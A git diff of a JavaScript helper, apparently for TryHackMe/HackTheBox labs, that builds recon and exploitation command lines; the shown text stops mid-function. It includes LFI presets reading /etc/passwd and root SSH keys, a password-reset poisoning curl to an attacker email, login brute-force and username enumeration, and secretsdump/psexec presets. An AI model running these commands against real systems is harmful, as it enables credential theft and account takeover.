@@ -1,20 +1,88 @@
+/**
+ * Recon / exploit tool builders for THM & HTB bounty workspaces.
+ * Commands are built for a Linux attacker box (Kali) unless noted.
+ * Incompatible options are normalized so they cannot be selected together.
+ */
 (function () {
     const IP_RE = /^(?:(?:25[0-5]|2[0-4]\d|1?\d?\d)\.){3}(?:25[0-5]|2[0-4]\d|1?\d?\d)$|^[\da-fA-F:]+$/;
-    const DOMAIN_RE = /^(?:[a-z0-9](?:[a-z0-9-]{0,61}[a-z0-9])?\.)+[a-z]{2,}$/i;
+    const DOMAIN_RE = /^(?:[a-z0-9](?:[a-z0-9-]{0,61}[a-z0-9])?\.)+[a-z0-9]{2,}$/i;
 
     const STORAGE_PREFIX = 'reconToolConfig_';
+    const WL_DNS = '/usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt';
+    const WL_DNS_NAME = '/usr/share/seclists/Discovery/DNS/namelist.txt';
+    const WL_USERS = '/usr/share/seclists/Usernames/Names/names.txt';
+    const WL_PASS = '/usr/share/seclists/Passwords/Common-Credentials/10-million-password-list-top-100.txt';
+    const WL_DIRS = '/usr/share/seclists/Discovery/Web-Content/common.txt';
 
+    /**
+     * phase: which kill-chain toolbox shows the tool
+     * category: UI grouping inside that toolbox
+     * shell: attacker OS expected for the built command
+     */
     const TOOL_META = {
-        nmap: { label: 'Nmap', tabLabel: 'Nmap Scan', accent: 'blue', targetType: 'ip', needsVpn: true },
-        shodan: { label: 'Shodan', tabLabel: 'Shodan', accent: 'red', targetType: 'any', needsVpn: false },
-        maltego: { label: 'Maltego', tabLabel: 'Maltego', accent: 'orange', targetType: 'any', needsVpn: false },
-        theharvester: { label: 'theHarvester', tabLabel: 'theHarvester', accent: 'green', targetType: 'domain', needsVpn: false },
-        whois: { label: 'WHOIS', tabLabel: 'WHOIS', accent: 'slate', targetType: 'any', needsVpn: false },
-        censys: { label: 'Censys', tabLabel: 'Censys', accent: 'purple', targetType: 'any', needsVpn: false },
-        burp: { label: 'Burp Suite', tabLabel: 'Burp Passive', accent: 'amber', targetType: 'url', needsVpn: false },
+        nmap: { label: 'Nmap', tabLabel: 'Nmap Scan', accent: 'blue', targetType: 'ip', needsVpn: true, phase: 'recon', category: 'Network', shell: 'linux' },
+        dig: { label: 'dig', tabLabel: 'DNS dig', accent: 'cyan', targetType: 'domain', needsVpn: true, phase: 'recon', category: 'DNS', shell: 'linux' },
+        dnsenum: { label: 'dnsenum', tabLabel: 'dnsenum', accent: 'cyan', targetType: 'domain', needsVpn: true, phase: 'recon', category: 'DNS', shell: 'linux' },
+        dnsrecon: { label: 'dnsrecon', tabLabel: 'dnsrecon', accent: 'cyan', targetType: 'domain', needsVpn: true, phase: 'recon', category: 'DNS', shell: 'linux' },
+        subfinder: { label: 'subfinder', tabLabel: 'subfinder', accent: 'teal', targetType: 'domain', needsVpn: false, phase: 'recon', category: 'DNS', shell: 'linux' },
+        amass: { label: 'Amass', tabLabel: 'Amass', accent: 'teal', targetType: 'domain', needsVpn: false, phase: 'recon', category: 'DNS', shell: 'linux' },
+        sublist3r: { label: 'Sublist3r', tabLabel: 'Sublist3r', accent: 'teal', targetType: 'domain', needsVpn: false, phase: 'recon', category: 'DNS', shell: 'linux' },
+        hosts: { label: '/etc/hosts', tabLabel: 'hosts', accent: 'slate', targetType: 'any', needsVpn: false, phase: 'recon', category: 'DNS', shell: 'linux' },
+        ffuf: { label: 'ffuf', tabLabel: 'ffuf', accent: 'pink', targetType: 'any', needsVpn: true, phase: 'recon', category: 'Web', shell: 'linux' },
+        curl: { label: 'curl', tabLabel: 'curl', accent: 'amber', targetType: 'url', needsVpn: true, phase: 'recon', category: 'Web', shell: 'linux' },
+        shodan: { label: 'Shodan', tabLabel: 'Shodan', accent: 'red', targetType: 'any', needsVpn: false, phase: 'recon', category: 'OSINT', shell: 'linux' },
+        maltego: { label: 'Maltego', tabLabel: 'Maltego', accent: 'orange', targetType: 'any', needsVpn: false, phase: 'recon', category: 'OSINT', shell: 'any' },
+        theharvester: { label: 'theHarvester', tabLabel: 'theHarvester', accent: 'green', targetType: 'domain', needsVpn: false, phase: 'recon', category: 'OSINT', shell: 'linux' },
+        whois: { label: 'WHOIS', tabLabel: 'WHOIS', accent: 'slate', targetType: 'any', needsVpn: false, phase: 'recon', category: 'OSINT', shell: 'linux' },
+        censys: { label: 'Censys', tabLabel: 'Censys', accent: 'purple', targetType: 'any', needsVpn: false, phase: 'recon', category: 'OSINT', shell: 'linux' },
+        burp: { label: 'Burp Suite', tabLabel: 'Burp Passive', accent: 'amber', targetType: 'url', needsVpn: false, phase: 'recon', category: 'Web', shell: 'any' },
+        lfi: { label: 'LFI', tabLabel: 'LFI', accent: 'red', targetType: 'url', needsVpn: true, phase: 'exploit', category: 'Web', shell: 'linux' },
+        msf: { label: 'Metasploit', tabLabel: 'msfconsole', accent: 'purple', targetType: 'ip', needsVpn: true, phase: 'exploit', category: 'Framework', shell: 'linux' },
+        impacket: { label: 'Impacket', tabLabel: 'Impacket', accent: 'orange', targetType: 'ip', needsVpn: true, phase: 'exploit', category: 'Credentials', shell: 'linux' },
+        linuxenum: { label: 'Linux Enum', tabLabel: 'Linux Enum', accent: 'green', targetType: 'any', needsVpn: false, phase: 'exploit', category: 'Post', shell: 'linux-target' },
     };
 
+    const CATEGORY_ORDER = ['Network', 'DNS', 'Web', 'OSINT', 'Framework', 'Credentials', 'Post'];
+
     const PRESETS = {
+        dig: {
+            'records': { preset: 'records', mode: 'records', record: 'ANY', nameserver: '', axfr: false },
+            'axfr-lab': { preset: 'axfr-lab', mode: 'axfr', record: 'AXFR', nameserver: '', axfr: true },
+            'reverse': { preset: 'reverse', mode: 'reverse', record: 'PTR', nameserver: '', axfr: false },
+        },
+        dnsenum: {
+            'quick': { preset: 'quick', mode: 'quick', wordlist: '', useTargetDns: true },
+            'brute': { preset: 'brute', mode: 'brute', wordlist: WL_DNS, useTargetDns: true },
+        },
+        dnsrecon: {
+            'std': { preset: 'std', mode: 'std', wordlist: '' },
+            'brute': { preset: 'brute', mode: 'brute', wordlist: WL_DNS },
+        },
+        subfinder: {
+            'passive': { preset: 'passive', silent: true, recursive: false },
+        },
+        amass: {
+            'passive': { preset: 'passive', mode: 'passive' },
+            'active': { preset: 'active', mode: 'active' },
+        },
+        sublist3r: {
+            'basic': { preset: 'basic', bruteforce: false, threads: '10', ports: '' },
+            'brute': { preset: 'brute', bruteforce: true, threads: '50', ports: '80,443' },
+        },
+        hosts: {
+            'add-host': { preset: 'add-host', hostname: '' },
+        },
+        ffuf: {
+            'vhost': { preset: 'vhost', mode: 'vhost', wordlist: WL_DNS_NAME, filterSize: '', matchCode: '', matchRegex: '', path: '/', filterCode: '' },
+            'dirs': { preset: 'dirs', mode: 'dirs', wordlist: WL_DIRS, filterSize: '', matchCode: '200,301,302,403', matchRegex: '', path: '/FUZZ', filterCode: '' },
+            'user-enum': { preset: 'user-enum', mode: 'user-enum', wordlist: WL_USERS, path: '/customers/signup', matchRegex: 'username already exists', filterCode: '', matchCode: '', filterSize: '' },
+            'brute': { preset: 'brute', mode: 'brute', wordlist: WL_USERS, passlist: WL_PASS, path: '/customers/login', filterCode: '200', matchRegex: '', matchCode: '', filterSize: '' },
+        },
+        curl: {
+            'headers': { preset: 'headers', mode: 'headers', path: '/', cookie: '', username: '', email: '', attackerEmail: '' },
+            'cookie': { preset: 'cookie', mode: 'cookie', path: '/cookie-test', cookie: 'logged_in=true; admin=true', username: '', email: '', attackerEmail: '' },
+            'reset-pollute': { preset: 'reset-pollute', mode: 'reset-pollute', path: '/customers/reset', cookie: '', username: 'robert', email: '', attackerEmail: '' },
+        },
         shodan: {
             'host-lookup': { preset: 'host-lookup', mode: 'host', facets: 'ports,vulns,ssl', history: false },
             'domain-info': { preset: 'domain-info', mode: 'domain', facets: 'subdomains,dns', history: true },
@@ -45,31 +113,180 @@
             'spider-light': { preset: 'spider-light', mode: 'spider', includeSubdomains: true, crawl: true, audit: false },
             'passive-audit': { preset: 'passive-audit', mode: 'audit-passive', includeSubdomains: true, crawl: false, audit: true },
         },
+        lfi: {
+            'linux-passwd': { preset: 'linux-passwd', os: 'linux', param: 'file', path: '/etc/passwd', traversal: '' },
+            'linux-ssh': { preset: 'linux-ssh', os: 'linux', param: 'file', path: '/root/.ssh/id_rsa', traversal: '../'.repeat(8) },
+            'win-boot': { preset: 'win-boot', os: 'windows', param: 'file', path: 'C:\\boot.ini', traversal: '' },
+        },
+        msf: {
+            'db-setup': { preset: 'db-setup', mode: 'db-setup', module: '', smbUser: '', smbPass: '', lhost: '', lport: '4444' },
+            'http-version': { preset: 'http-version', mode: 'aux', module: 'auxiliary/scanner/http/http_version', smbUser: '', smbPass: '', lhost: '', lport: '4444', rport: '80' },
+            'smb-login': { preset: 'smb-login', mode: 'aux', module: 'auxiliary/scanner/smb/smb_login', smbUser: 'penny', smbPass: '', lhost: '', lport: '4444', rport: '445' },
+            'psexec': { preset: 'psexec', mode: 'psexec', module: 'exploit/windows/smb/psexec', smbUser: '', smbPass: '', lhost: '', lport: '4444', rport: '445' },
+        },
+        impacket: {
+            'smbexec': { preset: 'smbexec', mode: 'smbexec', username: '', password: '' },
+            'secretsdump': { preset: 'secretsdump', mode: 'secretsdump', username: '', password: '' },
+            'psexec': { preset: 'psexec', mode: 'psexec', username: '', password: '' },
+        },
+        linuxenum: {
+            'quick': { preset: 'quick', mode: 'quick' },
+            'full': { preset: 'full', mode: 'full' },
+            'linpeas': { preset: 'linpeas', mode: 'linpeas' },
+        },
     };
 
     function defaultConfig(toolId) {
+        const first = PRESETS[toolId] && Object.values(PRESETS[toolId])[0];
         const map = {
-            shodan: { ...PRESETS.shodan['host-lookup'], customQuery: '' },
-            maltego: { ...PRESETS.maltego['domain-passive'], customEntity: '' },
-            theharvester: { ...PRESETS.theharvester['quick'] },
-            whois: { ...PRESETS.whois['domain'] },
-            censys: { ...PRESETS.censys['host'], customQuery: '' },
-            burp: { ...PRESETS.burp['scope-passive'], scopeUrl: '', proxyPort: '8080' },
+            dig: { ...(PRESETS.dig.records), targetOverride: '' },
+            dnsenum: { ...(PRESETS.dnsenum.quick), targetOverride: '' },
+            dnsrecon: { ...(PRESETS.dnsrecon.std), targetOverride: '' },
+            subfinder: { ...(PRESETS.subfinder.passive), targetOverride: '' },
+            amass: { ...(PRESETS.amass.passive), targetOverride: '' },
+            sublist3r: { ...(PRESETS.sublist3r.basic), targetOverride: '' },
+            hosts: { ...(PRESETS.hosts['add-host']), targetOverride: '' },
+            ffuf: { ...(PRESETS.ffuf.vhost), vhostBase: '', targetOverride: '', passlist: WL_PASS },
+            curl: { ...(PRESETS.curl.headers), targetOverride: '', port: '' },
+            shodan: { ...PRESETS.shodan['host-lookup'], customQuery: '', targetOverride: '' },
+            maltego: { ...PRESETS.maltego['domain-passive'], customEntity: '', targetOverride: '' },
+            theharvester: { ...PRESETS.theharvester.quick, targetOverride: '' },
+            whois: { ...PRESETS.whois.domain, targetOverride: '' },
+            censys: { ...PRESETS.censys.host, customQuery: '', targetOverride: '' },
+            burp: { ...PRESETS.burp['scope-passive'], scopeUrl: '', proxyPort: '8080', targetOverride: '' },
+            lfi: { ...PRESETS.lfi['linux-passwd'], baseUrl: '', targetOverride: '' },
+            msf: { ...PRESETS.msf['db-setup'], targetOverride: '' },
+            impacket: { ...PRESETS.impacket.smbexec, targetOverride: '' },
+            linuxenum: { ...PRESETS.linuxenum.quick },
         };
-        return map[toolId] ? { ...map[toolId] } : {};
+        return map[toolId] ? { ...map[toolId] } : (first ? { ...first } : {});
+    }
+
+    /** Clear options that cannot be combined. */
+    function normalizeConfig(toolId, config) {
+        const c = { ...defaultConfig(toolId), ...config };
+
+        if (toolId === 'dig') {
+            if (c.mode === 'axfr') {
+                c.axfr = true;
+                c.record = 'AXFR';
+            } else if (c.mode === 'reverse') {
+                c.axfr = false;
+                c.record = 'PTR';
+            } else {
+                c.axfr = false;
+                if (c.record === 'AXFR') c.record = 'ANY';
+            }
+        }
+
+        if (toolId === 'amass') {
+            // passive XOR active — never both flags
+            if (c.mode === 'passive') c.active = false;
+            else c.active = true;
+        }
+
+        if (toolId === 'dnsrecon') {
+            if (c.mode !== 'brute') c.wordlist = '';
+        }
+
+        if (toolId === 'dnsenum') {
+            if (c.mode === 'quick') c.wordlist = '';
+            else if (!c.wordlist) c.wordlist = WL_DNS;
+        }
+
+        if (toolId === 'sublist3r') {
+            if (!c.bruteforce) c.threads = c.threads || '10';
+        }
+
+        if (toolId === 'ffuf') {
+            // Modes are exclusive; clear filters that fight each other
+            if (c.mode === 'vhost') {
+                c.path = c.path || '/';
+                // matchCode + filterCode both set → prefer filterSize/match for vhost noise
+                if (c.matchCode && c.filterCode) c.filterCode = '';
+            }
+            if (c.mode === 'dirs') {
+                if (c.matchCode && c.filterCode) c.filterCode = '';
+            }
+            if (c.mode === 'user-enum') {
+                c.filterCode = '';
+                c.filterSize = '';
+                if (!c.matchRegex) c.matchRegex = 'username already exists';
+            }
+            if (c.mode === 'brute') {
+                c.matchRegex = '';
+                c.matchCode = '';
+                c.filterSize = '';
+                if (!c.filterCode) c.filterCode = '200';
+                if (!c.passlist) c.passlist = WL_PASS;
+            }
+            // Never allow -mc and -fc together (conflicting result sets)
+            if (c.matchCode && c.filterCode) c.filterCode = '';
+        }
+
+        if (toolId === 'curl') {
+            if (c.mode === 'headers') {
+                c.cookie = '';
+                c.username = '';
+                c.attackerEmail = '';
+            }
+            if (c.mode === 'cookie') {
+                c.username = '';
+                c.email = '';
+                c.attackerEmail = '';
+            }
+            if (c.mode === 'reset-pollute') {
+                c.cookie = '';
+            }
+        }
+
+        if (toolId === 'lfi') {
+            if (c.os === 'windows') {
+                if (String(c.path || '').startsWith('/')) c.path = 'C:\\boot.ini';
+            } else {
+                c.os = 'linux';
+                if (/^[A-Za-z]:\\/.test(String(c.path || ''))) c.path = '/etc/passwd';
+            }
+        }
+
+        if (toolId === 'msf') {
+            if (c.mode === 'db-setup') {
+                c.module = '';
+                c.smbUser = '';
+                c.smbPass = '';
+            }
+            if (c.mode === 'aux' && c.preset === 'http-version') {
+                c.module = 'auxiliary/scanner/http/http_version';
+            }
+            if (c.mode === 'psexec') {
+                c.module = 'exploit/windows/smb/psexec';
+            }
+        }
+
+        if (toolId === 'theharvester') {
+            // DNS brute is noisy; keep with full profile only by default — user can still toggle
+        }
+
+        if (toolId === 'burp') {
+            if (c.mode === 'passive') { c.crawl = false; c.audit = false; }
+            if (c.mode === 'spider') { c.crawl = true; c.audit = false; }
+            if (c.mode === 'audit-passive') { c.crawl = false; c.audit = true; }
+        }
+
+        return c;
     }
 
     function loadConfig(toolId) {
         try {
             const saved = JSON.parse(localStorage.getItem(STORAGE_PREFIX + toolId) || '{}');
-            return { ...defaultConfig(toolId), ...saved };
+            return normalizeConfig(toolId, { ...defaultConfig(toolId), ...saved });
         } catch (_) {
             return defaultConfig(toolId);
         }
     }
 
     function saveConfig(toolId, config) {
-        localStorage.setItem(STORAGE_PREFIX + toolId, JSON.stringify(config));
+        localStorage.setItem(STORAGE_PREFIX + toolId, JSON.stringify(normalizeConfig(toolId, config)));
     }
 
     function resolveTarget(toolId, targetIp, targetName, config) {
@@ -82,71 +299,359 @@
         if (meta?.targetType === 'domain' && DOMAIN_RE.test(name)) return name.toLowerCase();
         if (meta?.targetType === 'url') {
             if (/^https?:\/\//i.test(name)) return name;
-            if (DOMAIN_RE.test(name)) return `https://${name.toLowerCase()}`;
+            if (DOMAIN_RE.test(name)) return `http://${name.toLowerCase()}`;
             if (IP_RE.test(ip)) return `http://${ip}`;
         }
         if (DOMAIN_RE.test(name)) return name.toLowerCase();
         return ip || name;
     }
 
+    function resolveDomain(targetIp, targetName, config) {
+        const custom = String(config?.targetOverride || '').trim();
+        if (custom && DOMAIN_RE.test(custom)) return custom.toLowerCase();
+        const name = String(targetName || '').trim();
+        if (DOMAIN_RE.test(name)) return name.toLowerCase();
+        if (custom) return custom;
+        return name || '';
+    }
+
+    function httpBase(targetIp, targetName, config) {
+        const override = String(config?.targetOverride || config?.baseUrl || '').trim();
+        if (/^https?:\/\//i.test(override)) return override.replace(/\/$/, '');
+        const name = String(targetName || '').trim();
+        const ip = String(targetIp || '').trim();
+        if (/^https?:\/\//i.test(name)) return name.replace(/\/$/, '');
+        if (DOMAIN_RE.test(name)) return `http://${name.toLowerCase()}`;
+        if (IP_RE.test(ip)) {
+            const port = String(config?.port || '').trim();
+            return port ? `http://${ip}:${port}` : `http://${ip}`;
+        }
+        return override.replace(/\/$/, '');
+    }
+
+    function toolsForPhase(phase) {
+        return Object.keys(TOOL_META).filter(id => TOOL_META[id].phase === phase);
+    }
+
+    function groupToolsByCategory(toolIds) {
+        const groups = {};
+        for (const id of toolIds) {
+            const cat = TOOL_META[id].category || 'Other';
+            if (!groups[cat]) groups[cat] = [];
+            groups[cat].push(id);
+        }
+        return CATEGORY_ORDER.filter(c => groups[c]?.length).map(c => ({ category: c, tools: groups[c] }));
+    }
+
     function validate(toolId, config, targetIp, targetName) {
         const errors = [];
         const warnings = [];
-        const target = resolveTarget(toolId, targetIp, targetName, config);
+        const c = normalizeConfig(toolId, config);
+        const target = resolveTarget(toolId, targetIp, targetName, c);
+        const domain = resolveDomain(targetIp, targetName, c);
+        const ip = String(targetIp || '').trim();
 
-        if (!target) errors.push('Set a target IP or domain on the workspace.');
+        if (TOOL_META[toolId]?.shell === 'linux') {
+            warnings.push('Run on Kali/Linux attacker shell (not PowerShell).');
+        }
+        if (TOOL_META[toolId]?.shell === 'linux-target') {
+            warnings.push('Run inside a Linux target shell (after foothold) — not on your Windows host.');
+        }
 
-        if (toolId === 'shodan') {
-            if (config.mode === 'host' && target && !IP_RE.test(target)) errors.push('Host lookup requires an IP address.');
-            if (config.mode === 'domain' && target && !DOMAIN_RE.test(target)) errors.push('Domain mode requires a valid domain.');
-            if (config.mode === 'search' && !String(config.query || config.customQuery || '').trim()) {
-                errors.push('Search mode requires a Shodan query.');
+        switch (toolId) {
+            case 'dig': {
+                if (c.mode === 'reverse') {
+                    if (!IP_RE.test(target) && !IP_RE.test(ip)) errors.push('Reverse dig needs a target IP.');
+                } else if (!domain && !DOMAIN_RE.test(target)) {
+                    errors.push('Set a domain on the workspace (e.g. box.htb / room.thm).');
+                }
+                if (c.mode === 'axfr' && !String(c.nameserver || ip).trim()) {
+                    errors.push('AXFR needs a nameserver — set Nameserver or workspace IP (lab DNS).');
+                }
+                if (c.mode === 'axfr') warnings.push('AXFR against public DNS usually fails — use the lab DNS IP (@TARGET_IP).');
+                break;
             }
-            warnings.push('Requires Shodan CLI (`pip install shodan`) and `shodan init <API_KEY>`.');
-        }
-
-        if (toolId === 'theharvester') {
-            if (target && !DOMAIN_RE.test(target)) errors.push('theHarvester requires a domain (set target name or override).');
-            if (!String(config.sources || '').trim()) errors.push('Select at least one source.');
-            warnings.push('Passive OSINT only — avoid aggressive rate limits on search engines.');
-        }
-
-        if (toolId === 'whois') {
-            if (!target) errors.push('Enter a domain, IP, or ASN target.');
-            if (config.mode === 'domain' && target && !DOMAIN_RE.test(target)) errors.push('Domain WHOIS requires a valid domain.');
-            if (config.mode === 'ip' && target && !IP_RE.test(target)) errors.push('IP WHOIS requires a valid IP.');
-            if (config.mode === 'asn' && target && !/^AS?\d+$/i.test(target)) warnings.push('ASN mode expects format like AS15169 or 15169.');
-        }
-
-        if (toolId === 'censys') {
-            if (config.mode === 'host' && target && !IP_RE.test(target)) errors.push('Censys host lookup requires an IP.');
-            if (config.mode === 'search' && !String(config.query || config.customQuery || '').trim()) {
-                errors.push('Search mode requires a Censys query.');
+            case 'dnsenum':
+            case 'dnsrecon':
+            case 'subfinder':
+            case 'amass':
+            case 'sublist3r': {
+                if (!domain && !DOMAIN_RE.test(target)) errors.push('DNS tools need a domain (workspace name or override).');
+                if (toolId === 'dnsenum' && c.useTargetDns && !ip) warnings.push('Lab mode: set workspace IP so --dnsserver points at the box.');
+                if (toolId === 'amass' && c.mode === 'active') warnings.push('Active Amass can be noisy — prefer passive on shared labs.');
+                break;
             }
-            warnings.push('Requires Censys CLI or API credentials in environment (CENSYS_API_ID / CENSYS_API_SECRET).');
+            case 'hosts': {
+                if (!ip) errors.push('Workspace IP required to build /etc/hosts entry.');
+                if (!String(c.hostname || domain).trim()) errors.push('Enter a hostname (e.g. ftp.internal.domain.htb).');
+                warnings.push('Requires sudo on the attacker machine.');
+                break;
+            }
+            case 'ffuf': {
+                const base = httpBase(targetIp, targetName, c);
+                if (!base) errors.push('Set target IP/domain for ffuf URL.');
+                if (c.mode === 'vhost' && !String(c.vhostBase || domain).trim()) {
+                    errors.push('VHost mode needs a base domain (e.g. acmeitsupport.thm).');
+                }
+                if (!String(c.wordlist || '').trim()) errors.push('Wordlist path required.');
+                if (c.mode === 'brute' && !String(c.passlist || '').trim()) errors.push('Brute mode needs a password wordlist.');
+                if (c.matchCode && c.filterCode) errors.push('Do not use Match Code (-mc) and Filter Code (-fc) together.');
+                warnings.push('Wordlists: prefer /usr/share/seclists/... on Kali.');
+                break;
+            }
+            case 'curl': {
+                if (!httpBase(targetIp, targetName, c)) errors.push('Set target IP or URL.');
+                if (c.mode === 'reset-pollute' && !String(c.username || '').trim()) errors.push('Reset pollution needs a username.');
+                break;
+            }
+            case 'lfi': {
+                if (!httpBase(targetIp, targetName, c)) errors.push('Set base URL or target IP.');
+                if (!String(c.param || '').trim()) errors.push('Parameter name required (e.g. file).');
+                if (!String(c.path || '').trim()) errors.push('File path required.');
+                if (c.os === 'windows') warnings.push('Windows LFI paths — only if the web app runs on Windows.');
+                else warnings.push('Linux LFI paths — only if the web app runs on Linux.');
+                break;
+            }
+            case 'msf': {
+                if (c.mode !== 'db-setup' && !ip && !target) errors.push('Set target IP for Metasploit modules.');
+                if (c.mode === 'psexec' && (!c.smbUser || !c.smbPass)) errors.push('PsExec needs SMB user + password.');
+                if (c.mode === 'psexec' && !c.lhost) warnings.push('Set LHOST to your attacker VPN/tun IP.');
+                warnings.push('Paste into msfconsole (or run the echo block to open it).');
+                break;
+            }
+            case 'impacket': {
+                if (!ip && !IP_RE.test(target)) errors.push('Impacket needs a target IP.');
+                if (!String(c.username || '').trim() || !String(c.password || '').trim()) {
+                    errors.push('Username and password required.');
+                }
+                warnings.push('Windows/SMB targets only — not for Linux SSH boxes.');
+                break;
+            }
+            case 'linuxenum': {
+                warnings.push('Run after you have a Linux shell on the target.');
+                break;
+            }
+            case 'shodan': {
+                if (!target) errors.push('Set a target IP or domain on the workspace.');
+                if (c.mode === 'host' && target && !IP_RE.test(target)) errors.push('Host lookup requires an IP address.');
+                if (c.mode === 'domain' && target && !DOMAIN_RE.test(target)) errors.push('Domain mode requires a valid domain.');
+                if (c.mode === 'search' && !String(c.query || c.customQuery || '').trim()) errors.push('Search mode requires a Shodan query.');
+                warnings.push('Requires Shodan CLI + `shodan init <API_KEY>`.');
+                break;
+            }
+            case 'theharvester': {
+                if (target && !DOMAIN_RE.test(target) && !domain) errors.push('theHarvester requires a domain.');
+                if (!String(c.sources || '').trim()) errors.push('Select at least one source.');
+                if (c.dnsBrute) warnings.push('DNS brute (-c) is active recon — not passive OSINT.');
+                break;
+            }
+            case 'whois': {
+                if (!target) errors.push('Enter a domain, IP, or ASN target.');
+                if (c.mode === 'domain' && target && !DOMAIN_RE.test(target) && !/^AS?\d+$/i.test(target)) {
+                    if (!DOMAIN_RE.test(target)) errors.push('Domain WHOIS requires a valid domain.');
+                }
+                if (c.mode === 'ip' && target && !IP_RE.test(target)) errors.push('IP WHOIS requires a valid IP.');
+                break;
+            }
+            case 'censys': {
+                if (c.mode === 'host' && target && !IP_RE.test(target)) errors.push('Censys host lookup requires an IP.');
+                if (c.mode === 'search' && !String(c.query || c.customQuery || '').trim()) errors.push('Search mode requires a query.');
+                warnings.push('Requires Censys API credentials.');
+                break;
+            }
+            case 'maltego': {
+                if (!target) errors.push('Set a target entity value.');
+                warnings.push('GUI workflow — command is a reminder, not a CLI tool.');
+                break;
+            }
+            case 'burp': {
+                const scope = String(c.scopeUrl || target || '').trim();
+                if (!scope) errors.push('Set a scope URL or target.');
+                if (c.mode === 'spider') warnings.push('Spider is active-ish — use carefully on labs.');
+                else warnings.push('Passive Burp scope helpers only.');
+                break;
+            }
+            default:
+                if (!target) errors.push('Set a target IP or domain on the workspace.');
         }
 
-        if (toolId === 'maltego') {
-            if (!target) errors.push('Set a target entity value.');
-            warnings.push('Maltego is GUI-based — command exports a passive transform workflow for manual use.');
-        }
-
-        if (toolId === 'burp') {
-            const scope = String(config.scopeUrl || target || '').trim();
-            if (!scope) errors.push('Set a scope URL or target.');
-            warnings.push('Passive mode only — no active crawling unless Spider preset is selected.');
-            warnings.push('Launch Burp Suite Pro and import scope; CLI launches project shell if installed.');
-        }
-
-        return { valid: errors.length === 0, errors, warnings, target, config };
+        return { valid: errors.length === 0, errors, warnings, target, config: c };
     }
 
     function buildCommand(toolId, config, targetIp, targetName) {
         const result = validate(toolId, config, targetIp, targetName);
-        const target = result.target;
         const c = result.config;
+        const target = result.target;
+        const domain = resolveDomain(targetIp, targetName, c) || target;
+        const ip = String(targetIp || '').trim();
+        const base = httpBase(targetIp, targetName, c);
 
         switch (toolId) {
+            case 'dig': {
+                if (c.mode === 'reverse') {
+                    const addr = IP_RE.test(target) ? target : ip;
+                    return `dig -x ${addr}`;
+                }
+                const ns = String(c.nameserver || (c.mode === 'axfr' ? ip : '')).trim();
+                const nsPart = ns ? `@${ns}` : '';
+                if (c.mode === 'axfr' || c.axfr) {
+                    return `dig AXFR ${domain} ${nsPart}`.replace(/\s+/g, ' ').trim();
+                }
+                const rec = (c.record && c.record !== 'ANY') ? c.record : 'ANY';
+                return `dig ${domain} ${rec} ${nsPart}`.replace(/\s+/g, ' ').trim();
+            }
+            case 'dnsenum': {
+                const parts = ['dnsenum'];
+                if (c.useTargetDns && ip) parts.push('--dnsserver', ip);
+                if (c.mode === 'brute') {
+                    parts.push('--enum', '-p', '0', '-s', '0', '-f', c.wordlist || WL_DNS);
+                }
+                parts.push(domain);
+                return parts.join(' ');
+            }
+            case 'dnsrecon': {
+                if (c.mode === 'brute') {
+                    return `dnsrecon -d ${domain} -t brt -D ${c.wordlist || WL_DNS}`;
+                }
+                return `dnsrecon -d ${domain}`;
+            }
+            case 'subfinder': {
+                const parts = ['subfinder', '-d', domain];
+                if (c.silent) parts.push('-silent');
+                return parts.join(' ');
+            }
+            case 'amass': {
+                if (c.mode === 'passive') return `amass enum -passive -d ${domain}`;
+                return `amass enum -d ${domain}`;
+            }
+            case 'sublist3r': {
+                const parts = ['sublist3r', '-d', domain];
+                if (c.bruteforce) {
+                    parts.push('-b', '-t', String(c.threads || 50));
+                }
+                if (c.ports) parts.push('-p', c.ports);
+                return parts.join(' ');
+            }
+            case 'hosts': {
+                const host = String(c.hostname || domain).trim();
+                return `sudo sh -c 'echo "${ip} ${host}" >> /etc/hosts'`;
+            }
+            case 'ffuf': {
+                const vhostDomain = String(c.vhostBase || domain).trim();
+                if (c.mode === 'vhost') {
+                    const parts = [
+                        'ffuf', '-w', c.wordlist || WL_DNS_NAME,
+                        '-H', `"Host: FUZZ.${vhostDomain}"`,
+                        '-u', base || `http://${ip}`,
+                    ];
+                    if (c.filterSize) parts.push('-fs', c.filterSize);
+                    if (c.matchCode) parts.push('-mc', c.matchCode);
+                    return parts.join(' ');
+                }
+                if (c.mode === 'dirs') {
+                    const url = `${base}${c.path || '/FUZZ'}`.replace(/([^:])\/{2,}/g, '$1/');
+                    const parts = ['ffuf', '-w', c.wordlist || WL_DIRS, '-u', url];
+                    if (c.matchCode) parts.push('-mc', c.matchCode);
+                    if (c.filterCode) parts.push('-fc', c.filterCode);
+                    if (c.filterSize) parts.push('-fs', c.filterSize);
+                    return parts.join(' ');
+                }
+                if (c.mode === 'user-enum') {
+                    const url = `${base}${c.path || '/customers/signup'}`;
+                    const parts = [
+                        'ffuf', '-w', c.wordlist || WL_USERS,
+                        '-X', 'POST',
+                        '-d', '"username=FUZZ&email=x&password=x&cpassword=x"',
+                        '-H', '"Content-Type: application/x-www-form-urlencoded"',
+                        '-u', url,
+                    ];
+                    if (c.matchRegex) parts.push('-mr', `"${c.matchRegex}"`);
+                    return parts.join(' ');
+                }
+                // brute
+                {
+                    const url = `${base}${c.path || '/customers/login'}`;
+                    const parts = [
+                        'ffuf',
+                        '-w', `${c.wordlist || WL_USERS}:W1,${c.passlist || WL_PASS}:W2`,
+                        '-X', 'POST',
+                        '-d', '"username=W1&password=W2"',
+                        '-H', '"Content-Type: application/x-www-form-urlencoded"',
+                        '-u', url,
+                    ];
+                    if (c.filterCode) parts.push('-fc', c.filterCode);
+                    return parts.join(' ');
+                }
+            }
+            case 'curl': {
+                if (c.mode === 'headers') {
+                    return `curl -I ${base}${c.path && c.path !== '/' ? c.path : ''}`;
+                }
+                if (c.mode === 'cookie') {
+                    return `curl -H "Cookie: ${c.cookie || 'logged_in=true; admin=true'}" ${base}${c.path || '/cookie-test'}`;
+                }
+                // reset-pollute
+                {
+                    const emailQ = c.email || `${c.username}@${domain || 'target.thm'}`;
+                    const attacker = c.attackerEmail || 'attacker@hacker.com';
+                    const url = `${base}${c.path || '/customers/reset'}?email=${emailQ}`;
+                    return `curl '${url}' -H 'Content-Type: application/x-www-form-urlencoded' -d 'username=${c.username}&email=${attacker}'`;
+                }
+            }
+            case 'lfi': {
+                const param = c.param || 'file';
+                const filePath = `${c.traversal || ''}${c.path}`;
+                const url = `${base}?${param}=${encodeURIComponent(filePath)}`;
+                return `curl -s "${url}"`;
+            }
+            case 'msf': {
+                if (c.mode === 'db-setup') {
+                    return [
+                        'sudo systemctl start postgresql',
